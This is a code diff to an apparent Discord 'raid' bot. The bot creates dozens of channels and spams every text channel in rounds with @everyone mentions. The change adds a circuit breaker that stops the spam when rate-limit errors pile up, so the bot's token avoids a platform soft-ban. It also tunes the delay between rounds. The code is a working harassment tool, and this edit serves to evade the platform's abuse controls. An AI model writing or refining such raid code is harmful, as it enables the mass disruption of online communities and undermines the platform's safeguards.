@@ -1309,21 +1309,30 @@ async def raid(ctx, channels: int = 50, spam_rounds: int = 25, roles: int = 15):
         await asyncio.gather(*(spawn(i) for i in range(channels)), return_exceptions=True)
 
     # ===== SPAM every text channel we can see, in rounds =====
-    # Semaphore of 15 keeps us just under Discord's ~50/sec global cap so the
-    # whole bot doesn't get soft-banned mid-raid.
+    # Circuit breaker: if 429s pile up, abort the rest of the raid so Discord
+    # doesn't soft-ban the whole token for ~30 min.
     sem = asyncio.Semaphore(15)
+    breaker = {"429s": 0, "abort": False}
     async def task_spam():
         async def blast(ch: discord.TextChannel):
+            if breaker["abort"]:
+                return
             async with sem:
                 try:
                     await ch.send(RAID_MSG, allowed_mentions=allow_everyone)
                     counters["spam"] += 1
                 except discord.HTTPException as e:
                     if getattr(e, "status", None) == 429:
+                        breaker["429s"] += 1
+                        if breaker["429s"] >= 5:
+                            breaker["abort"] = True
                         await asyncio.sleep(2.0)
                 except Exception:
                     pass
         for _ in range(spam_rounds):
+            if breaker["abort"]:
+                print("[raid] circuit breaker tripped — aborting spam to save the token")
+                break
             targets = [c for c in guild.text_channels] + made_channels
             seen = set()
             targets = [c for c in targets if c and c.id not in seen and not seen.add(c.id)]
@@ -1331,7 +1340,7 @@ async def raid(ctx, channels: int = 50, spam_rounds: int = 25, roles: int = 15):
                 await asyncio.sleep(0.2)
                 continue
             await asyncio.gather(*(blast(c) for c in targets), return_exceptions=True)
-            await asyncio.sleep(0.3)
+            await asyncio.sleep(0.4)
 
     # ===== EVERYTHING AT ONCE =====
     await asyncio.gather(
